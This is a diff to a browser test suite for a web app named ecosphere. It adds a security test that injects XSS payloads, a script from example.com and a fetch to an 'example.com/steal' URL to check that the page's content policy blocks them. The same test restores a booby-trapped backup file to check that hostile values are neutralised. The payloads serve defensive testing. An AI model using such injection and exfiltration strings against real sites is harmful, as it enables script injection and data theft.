@@ -8,6 +8,7 @@ const require = createRequire(import.meta.url),
   { chromium } = require('playwright');
 const root = path.resolve(import.meta.dirname, '..'),
   page = path.join(root, 'index.html'),
+  code = path.join(root, 'app.js'),
   tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'ecosphere-'));
 const only = process.argv[2],
   photos = process.env.PHOTOS;
@@ -365,7 +366,7 @@ const T = {
     ok((await p.locator('.q .right').count()) === 5, 'answers marked');
   },
   async quizwin() {
-    const src = fs.readFileSync(page, 'utf8');
+    const src = fs.readFileSync(code, 'utf8');
     const pool = eval(src.match(/const quizPool = (\[[\s\S]*?\n\]);/)[1]);
     ok(pool.length === 40 && pool.every((x) => x.o.length === 3 && new Set(x.o).size === 3), '40 questions');
     const p = await pg();
@@ -586,7 +587,7 @@ const T = {
     ok((await p.locator('[data-game="pipe"] .pay').innerText()) === 'Practice only', 'card says practice');
   },
   async recycle() {
-    const items = eval(fs.readFileSync(page, 'utf8').match(/const sortItems = (\[[\s\S]*?\n\]);/)[1]);
+    const items = eval(fs.readFileSync(code, 'utf8').match(/const sortItems = (\[[\s\S]*?\n\]);/)[1]);
     ok(items.every((x) => x[3]) && items.filter((x) => x[4]).length >= 4, 'every item says why');
     const p = await pg();
     await p.click('[data-game="recycle"]');
@@ -1083,10 +1084,10 @@ const T = {
   },
   async leaderboard() {
     const c = await b.newContext({ serviceWorkers: 'block' });
-    await c.route(U, (r) =>
+    await c.route(U + 'app.js', (r) =>
       r.fulfill({
-        contentType: 'text/html',
-        body: fs.readFileSync(page, 'utf8').replace('const FIREBASE_CONFIG = null', 'const FIREBASE_CONFIG = {x:1}'),
+        contentType: 'text/javascript',
+        body: fs.readFileSync(code, 'utf8').replace('const FIREBASE_CONFIG = null', 'const FIREBASE_CONFIG = {x:1}'),
       }),
     );
     await c.route(/firebasejs/, (r) => {
@@ -1150,6 +1151,50 @@ const T = {
     ok(await p.evaluate(() => ({}).pts === undefined), 'an odd league name is harmless');
     await c.close();
   },
+  async security() {
+    const p = await pg(null);
+    const blocked = [];
+    await p.exposeFunction('note', (x) => blocked.push(x));
+    await p.evaluate(() => {
+      document.addEventListener('securitypolicyviolation', (e) => window.note(e.effectiveDirective));
+      const i = document.createElement('div');
+      i.innerHTML = '<img src="x" onerror="window.HACKED=1"><a id="jsl" href="javascript:window.HACKED=2">x</a>';
+      const s = document.createElement('script');
+      s.textContent = 'window.HACKED=3';
+      const far = document.createElement('script');
+      far.src = 'https://example.com/x.js';
+      document.body.append(i, s, far);
+      i.querySelector('#jsl').click();
+      return fetch('https://example.com/steal').catch(() => 0);
+    });
+    await p.waitForTimeout(500);
+    ok(!(await p.evaluate(() => window.HACKED)), 'code slipped into the page does not run');
+    ok(blocked.some((x) => x.startsWith('script-src')) && blocked.includes('connect-src'), 'other scripts and sites are blocked: ' + [...new Set(blocked)]);
+    ok(!/<script>|\son\w+="/.test(fs.readFileSync(page, 'utf8').replace(/<!--[^]*?-->/g, '')), 'no code written straight into the page');
+
+    // A backup made to attack the page
+    const evil = '"><img src=x onerror=window.HACKED=1>',
+      q = await pg(null);
+    const data = {
+      name: evil, bio: evil, league: evil, title: evil, avatar: evil, id: evil, nick: evil, proofLabel: evil, proofMeta: evil, activeTree: evil, biome: evil,
+      proofThumb: 'data:image/jpeg;base64,' + evil, challengeDate: day(), quizDate: day(), quizScore: evil, quizPicks: [evil, {}, 99], quizSet: evil,
+      lifetime: 'x', level: 9e99, coins: -5, points: 1e9, trees: ['oak', evil, ['oak'], ...Array(20000).fill('birch')], pets: [['bee'], 'bee', '__proto__'],
+      badges: ['first', 'first', evil], log: { [day()]: { pts: 5, h: { [evil]: 2, recycle: 1 }, x: [evil] }, [evil]: { pts: 1 } }, goal: { h: evil, n: 3, from: day() }, stats: { habits: { [evil]: 1 } },
+    };
+    await q.click('#meBtn');
+    await q.setInputFiles('#bkFile', { name: 'b.json', mimeType: 'application/json', buffer: Buffer.from(JSON.stringify({ app: 'ecosphere', v: 1, data })) });
+    await q.click('#bkYes');
+    await q.evaluate(() => (window.print = () => 0));
+    for (const n of ['forest', 'games', 'progress', 'today']) await q.go(n);
+    await q.click('#printBtn');
+    await q.click('#quizBtn');
+    const s = await q.S();
+    ok(!(await q.locator('img[src="x"]').count()) && !(await q.evaluate(() => window.HACKED)), 'a booby-trapped backup is shown as plain text');
+    ok(
+      s.proofThumb === '' && s.trees.every((t) => ['oak', 'birch'].includes(t)) && s.trees.length <= 10000 + s.level && s.pets.join() === 'bee' && s.quizPicks.join() === '0,0,2' && s.badges.filter((x) => x === 'first').length === 1,
+      'and its odd values are dropped',
+    );
+  },
   async tooold() {
     const old = await b.newContext({ serviceWorkers: 'block' });
     await old.addInitScript(() => delete HTMLDialogElement.prototype.showModal);
@@ -1165,7 +1210,7 @@ const T = {
   },
   async access() {
     // light-dark() and friends drop every color on iPads before iPadOS 17.5
-    ok(!/light-dark\([#r]|color-mix\(|oklch\(/.test(fs.readFileSync(page, 'utf8')), 'colors work in older browsers');
+    ok(!/light-dark\([#r]|color-mix\(|oklch\(/.test(fs.readFileSync(page, 'utf8') + fs.readFileSync(code, 'utf8')), 'colors work in older browsers');
     const axe = fs.readFileSync(require.resolve('axe-core/axe.min.js'), 'utf8');
     await Promise.all(
       ['light', 'dark'].map(async (cs) => {
